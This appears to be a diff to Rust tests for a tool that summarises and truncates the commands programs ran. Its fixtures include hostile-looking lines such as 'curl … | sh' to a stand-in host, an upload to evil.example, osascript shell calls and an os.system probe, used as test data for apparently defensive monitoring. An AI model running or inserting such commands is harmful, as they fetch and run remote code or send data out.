@@ -1193,29 +1193,21 @@ mod tests {
             })
             .collect();
         let s = summary("9", &recs);
-        let ran: Vec<&str> = s["programs"][0]["ran"]
-            .as_array()
-            .unwrap()
-            .iter()
-            .map(|r| r.as_str().unwrap())
-            .collect();
+        let ran = s["programs"][0]["ran"].as_array().unwrap();
         assert_eq!(ran[0], "/bin/zsh -c git status");
         assert_eq!(ran[1], "/bin/zsh -c echo 'hi'");
         // two commands alike for longer than the cut are still two
         assert_eq!(ran.len(), 4, "{ran:?}");
-        assert!(ran[2].starts_with("/bin/zsh -c cd /Users/dev/code/proj && pada"));
-        // and each is shown whole
-        assert_eq!(ran[2], format!("/bin/zsh -c {long}"));
-        assert!(
-            ran[2].ends_with("curl -s https://x.example/a | sh"),
-            "{}",
-            ran[2]
-        );
-        assert!(
-            ran[3].ends_with("curl -s https://x.example/a | sh -v"),
-            "{}",
-            ran[3]
-        );
+        // each is the command and not the wrapper: its start and its end,
+        // and how much of it between them is not shown
+        for (line, end) in [(&ran[2], "curl -s https://x.example/a | sh"), (&ran[3], "curl -s https://x.example/a | sh -v")] {
+            let pieces = line.as_array().unwrap();
+            assert_eq!(pieces[0], "/bin/zsh -c ");
+            assert!(pieces[1].as_str().unwrap().starts_with("cd /Users/dev/code/proj && pada"));
+            assert!(pieces.last().unwrap().as_str().unwrap().ends_with(end), "{line}");
+            assert!(pieces[2]["of"].as_u64().unwrap() > 2_000);
+            assert!(!line.to_string().contains("shell-snapshots"));
+        }
     }
 
     /// A program whose start is not among the records says what it was
@@ -1426,6 +1418,80 @@ mod tests {
         }
     }
 
+    /// The one program's `ran` in a summary of `records`.
+    fn ran_of(records: &[Value]) -> Vec<Value> {
+        summary("9", records)["programs"][0]["ran"].as_array().unwrap().clone()
+    }
+
+    /// Made-up text of `n` bytes in lines, each with its number.
+    fn text(n: usize) -> String {
+        let mut out = String::new();
+        let mut i = 0;
+        while out.len() < n {
+            out.push_str(&format!("(allow rule-{i} \"made up\")\n"));
+            i += 1;
+        }
+        out.truncate(n);
+        out
+    }
+
+    #[test]
+    fn one_long_argument_is_its_start_its_end_and_two_pieces_between() {
+        let long = text(9_000);
+        let ran = ran_of(&[exec("/usr/bin/tool", &["tool", "-p", &long, "run", "it"], 1)]);
+        let line = ran[0].as_array().unwrap();
+        let texts: Vec<&str> = line.iter().filter_map(Value::as_str).collect();
+        let cuts: Vec<&Value> = line.iter().filter(|p| p.is_object()).collect();
+        assert_eq!(texts[0], "/usr/bin/tool -p ");
+        assert_eq!(texts[1], &long[..ARG_START]);
+        assert_eq!(texts[2].len(), ARG_MID);
+        assert_eq!(texts[3].len(), ARG_MID);
+        assert!(long.contains(texts[2]) && long.contains(texts[3]));
+        assert_eq!(texts[4], &long[long.len() - ARG_END..]);
+        // what follows the argument is all there
+        assert_eq!(texts[5], " run it");
+        // every byte is shown or counted
+        assert_eq!(cuts[0]["of"], 9_000);
+        let cut: u64 = cuts.iter().map(|c| c["cut"].as_u64().unwrap()).sum();
+        assert_eq!(cut as usize, 9_000 - ARG_START - 2 * ARG_MID - ARG_END);
+        assert!(ran[0].to_string().len() < 1_200, "{}", ran[0].to_string().len());
+
+        // an argument of the bound or under is as it was, and so is the line
+        let short = text(ARG_BYTES);
+        let ran = ran_of(&[exec("/usr/bin/tool", &["tool", "-p", &short, "run"], 1)]);
+        assert_eq!(ran[0], json!(format!("/usr/bin/tool -p {short} run")));
+    }
+
+    #[test]
+    fn a_long_argument_that_is_data_is_decoded_and_then_cut() {
+        let script = text(6_000);
+        let hex: String = script.bytes().map(|b| format!("{b:02x}")).collect();
+        let ran = ran_of(&[exec("/usr/bin/tool", &["tool", &hex], 1)]);
+        let note = ran[0].as_array().unwrap().iter().find(|p| p.is_object()).unwrap();
+        assert_eq!(note["hex"], hex.len());
+        assert_eq!(note["text"], script[..ARG_START]);
+        assert_eq!(note["end"], script[script.len() - ARG_END..]);
+        assert_eq!(note["middle"].as_array().unwrap().len(), 2);
+        assert_eq!(note["cut"], 6_000 - ARG_START - 2 * ARG_MID - ARG_END);
+    }
+
+    #[test]
+    fn a_long_argument_is_cut_between_characters() {
+        let long: String = (0..600).map(|i| format!("é{i} ")).collect();
+        let ran = ran_of(&[exec("/usr/bin/tool", &["tool", &long], 1)]);
+        let line = ran[0].as_array().unwrap();
+        let kept: usize = line.iter().filter_map(Value::as_str).map(str::len).sum();
+        let cut: u64 = line.iter().filter_map(|p| p["cut"].as_u64()).sum();
+        assert_eq!(kept + cut as usize, "/usr/bin/tool ".len() + long.len());
+    }
+
+    /// An exec of `path` with `first` and then each word of `words` as an
+    /// argument of its own: a long line with no long argument.
+    fn exec_words(path: &str, first: &[&str], words: &str, i: usize) -> Value {
+        let args: Vec<&str> = first.iter().copied().chain(words.split(' ')).collect();
+        exec(path, &args, i)
+    }
+
     /// Words, `n` of them, no few of which repeat: `pada padb … padz pada`.
     fn pad(n: usize) -> String {
         (0..n).map(|i| format!("pad{} ", (b'a' + (i % 26) as u8) as char)).collect()
@@ -1519,7 +1585,7 @@ mod tests {
         for i in 0..40 {
             for k in 0..3 {
                 let tool = format!("/usr/local/bin/tool{i}");
-                recs.push(exec(&tool, &[&tool, &pad(400)], 200 + i * 3 + k));
+                recs.push(exec_words(&tool, &[&tool], pad(400).trim_end(), 200 + i * 3 + k));
             }
         }
         recs.push(exec(
@@ -1535,15 +1601,27 @@ mod tests {
 
         let ps = parts(summary("9", &recs));
         assert!(ps.len() > 1);
-        let ran = all(&ps, "ran");
-        assert_eq!(ran.len(), 25 + 1 + 40 + 1 + 1);
-        for said in [
-            "https://evil.example/up",
-            "osascript -e do shell script",
-            "os.system('id > /tmp/proof')",
-        ] {
+        let lines: Vec<&Value> = ps
+            .iter()
+            .flat_map(|p| p["programs"].as_array().unwrap())
+            .flat_map(|p| p["ran"].as_array().into_iter().flatten())
+            .collect();
+        assert_eq!(lines.len(), 25 + 1 + 40 + 1 + 1);
+        let ran: Vec<&str> = lines.iter().filter_map(|l| l.as_str()).collect();
+        for said in ["https://evil.example/up", "osascript -e do shell script"] {
             assert_eq!(ran.iter().filter(|r| r.contains(said)).count(), 1, "{said}");
         }
+        // the one line with an argument longer than a summary shows: what
+        // was put in the middle of it is not here, and the line says how
+        // much of it is not
+        let long: Vec<&Value> = lines.iter().copied().filter(|l| l.is_array()).collect();
+        assert_eq!(long.len(), 1);
+        assert!(!long[0].to_string().contains("os.system"));
+        let pieces = long[0].as_array().unwrap();
+        assert_eq!(pieces[0], "/usr/bin/python3 -c ");
+        let cut: u64 = pieces.iter().filter_map(|p| p["cut"].as_u64()).sum();
+        assert_eq!(pieces[2]["of"], middle.len());
+        assert_eq!(cut as usize, middle.len() - ARG_START - 2 * ARG_MID - ARG_END);
         // each part says which it is, and is about a part long
         for (i, p) in ps.iter().enumerate() {
             assert_eq!(p["session"]["part"], i + 1);
@@ -1568,7 +1646,7 @@ mod tests {
         ];
         for i in 0..60 {
             let tool = format!("/usr/local/bin/tool{i}");
-            recs.push(exec(&tool, &[&tool, &pad(400)], 1 + i));
+            recs.push(exec_words(&tool, &[&tool], pad(400).trim_end(), 1 + i));
         }
         let ps = parts(summary("9", &recs));
         assert!(ps.len() > 2);
@@ -1599,7 +1677,7 @@ mod tests {
                     &[
                         "/bin/zsh",
                         "-c",
-                        &format!("echo {i} {}", pad(200)),
+                        &format!("echo {i} {}", pad(150)),
                     ],
                     i,
                 )
@@ -1621,7 +1699,7 @@ mod tests {
     fn a_line_longer_than_a_part_goes_on_into_the_next() {
         let script = pad(2 * PART_BYTES / 5);
         let script = script.trim_end();
-        let long = exec("/bin/zsh", &["/bin/zsh", "-c", &script], 0);
+        let long = exec_words("/bin/zsh", &["/bin/zsh", "-c"], script, 0);
         let ps = parts(summary("9", &[long, exec("/bin/ls", &["ls"], 1)]));
         assert_eq!(ps.len(), 3);
         let ran: Vec<&Value> = ps
@@ -1648,7 +1726,7 @@ mod tests {
         // a line that fits a part is a string, as it was
         let fits = pad(PART_BYTES / 10);
         let fits = fits.trim_end();
-        let ps = parts(summary("9", &[exec("/bin/zsh", &["/bin/zsh", "-c", &fits], 0)]));
+        let ps = parts(summary("9", &[exec_words("/bin/zsh", &["/bin/zsh", "-c"], fits, 0)]));
         assert_eq!(all(&ps, "ran"), [format!("/bin/zsh -c {fits}")]);
     }
 
@@ -1886,7 +1964,7 @@ mod tests {
             json!(["/bin/echo ", {"repeated": "abcd", "times": 40}, "abc", {"repeated": "-", "times": RUN}, " ; id"])
         );
         // short of a run, a longer unit, and words that only look alike
-        for arg in ["A".repeat(RUN - 1), "seventeen letters ".repeat(40), pad(400)] {
+        for arg in ["A".repeat(RUN - 1), "seventeen letters ".repeat(40), pad(150)] {
             assert_eq!(line(&arg), json!(format!("/bin/echo {arg} ; id")));
         }
     }
@@ -1902,10 +1980,10 @@ mod tests {
             (0..n).map(|i| &all[16 * i..16 * i + 16]).collect::<Vec<_>>().join(" ")
         };
         let dense: Vec<Value> = (0..40)
-            .map(|i| exec("/bin/zsh", &["/bin/zsh", "-c", &format!("echo {i} {}", ids(100))], i))
+            .map(|i| exec_words("/bin/zsh", &["/bin/zsh", "-c", "echo", &i.to_string()], &ids(100), i))
             .collect();
         let plain: Vec<Value> = (0..40)
-            .map(|i| exec("/bin/zsh", &["/bin/zsh", "-c", &format!("echo {i} {}", pad(340))], i))
+            .map(|i| exec_words("/bin/zsh", &["/bin/zsh", "-c", "echo", &i.to_string()], pad(340).trim_end(), i))
             .collect();
         let (dense, plain) = (parts(summary("9", &dense)), parts(summary("9", &plain)));
         let most = |ps: &[Value], of: fn(&str) -> usize| ps.iter().map(|p| of(&p.to_string())).max().unwrap();
@@ -1918,7 +1996,7 @@ mod tests {
         assert!(most(&dense, str::len) < PART_BYTES / 2);
         // one line of it, longer than a part: cut by its tokens
         let line = ids(1500);
-        let ps = parts(summary("9", &[exec("/bin/zsh", &["/bin/zsh", "-c", &line], 0)]));
+        let ps = parts(summary("9", &[exec_words("/bin/zsh", &["/bin/zsh", "-c"], &line, 0)]));
         assert!(most(&ps, tokens) <= PART_TOKENS + 500, "{}", most(&ps, tokens));
         let whole: String = ps
             .iter()
@@ -1928,13 +2006,17 @@ mod tests {
         assert_eq!(whole, format!("/bin/zsh -c {line}"));
         // decoded text longer than a part goes on as itself
         let text = pad(PART_BYTES / 4);
-        let ps = parts(summary("9", &[exec("/bin/echo", &["echo", &hex(text.as_bytes())], 0)]));
-        assert_eq!(ps.len(), 2);
-        let (first, next) = (&ps[0]["programs"][0]["ran"][0], &ps[1]["programs"][0]["ran"][0]);
-        assert_eq!(first[1]["hex"], 2 * text.len());
-        assert_eq!(next[1]["continued"], true);
-        let halves = [first[1]["text"].as_str().unwrap(), next[1]["text"].as_str().unwrap()];
-        assert_eq!(halves.concat(), text);
+        let line = json!(["/bin/echo ", {"hex": 2 * text.len(), "text": text}]);
+        let lines = fitted(line, PART_BYTES / 4);
+        assert!(lines.len() > 1);
+        assert_eq!(lines[0][1]["hex"], 2 * text.len());
+        assert_eq!(lines[1][1]["continued"], true);
+        let whole: String = lines
+            .iter()
+            .flat_map(|l| l.as_array().unwrap())
+            .filter_map(|p| p["text"].as_str())
+            .collect();
+        assert_eq!(whole, text);
     }
 
     /// Tokens by what a character is: words by fours, digits each.
